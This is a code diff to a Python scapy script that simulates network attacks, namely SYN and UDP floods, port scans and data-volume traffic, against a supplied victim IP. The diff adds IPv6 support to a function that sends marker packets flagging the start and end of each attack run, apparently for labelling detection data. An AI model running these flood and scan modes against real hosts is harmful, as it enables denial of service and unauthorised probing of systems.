@@ -1,10 +1,21 @@
-from scapy.all import send, IP, TCP
+from scapy.all import send, IP, TCP, IP
+from scapy.layers.inet6 import IPv6
 from datetime import datetime, timezone, timedelta
 from os import system
 from time import sleep
+from ipaddress import ip_address
 
 def send_marker(marker_type, victim_ip):
-    marker_packet = IP(dst=victim_ip, tos=0x10)/TCP(
+    try:
+        ip_obj = ip_address(victim_ip)
+        is_ipv6 = ip_obj.version == 6
+    except ValueError:
+        raise ValueError(f"Invalid IP address: {victim_ip}")
+    if is_ipv6:
+        ip_layer = IPv6(dst=victim_ip)
+    else:
+        ip_layer = IP(dst=victim_ip, tos=0x10)
+    marker_packet = ip_layer / TCP(
         dport=9999,  # Special port for markers
         flags="E",  # Flags ECN-Echo (not common)
         seq=0x4D41524B if marker_type == "start" else 0x454E444D  # "MARK" o "ENDM" en hex
@@ -66,13 +77,11 @@ def data_volume(victim_ip, duration):
 
 if __name__ == "__main__":
     from argparse import ArgumentParser
-
     parser = ArgumentParser(description="Simulate a network attack")
     parser.add_argument("victim_ip", help="IP address of the victim")
     parser.add_argument("--type", default="syn_flood", choices=["syn_flood", "udp_flood", "port_scan", "data_volume"], help="Type of attack (default: syn_flood)")
     parser.add_argument("--duration", type=int, default=60, help="Duration of the attack in seconds (default: 60)")
     args = parser.parse_args()
-
     try:
         if args.type == "syn_flood":
             start, end = syn_flood(args.victim_ip, args.duration)
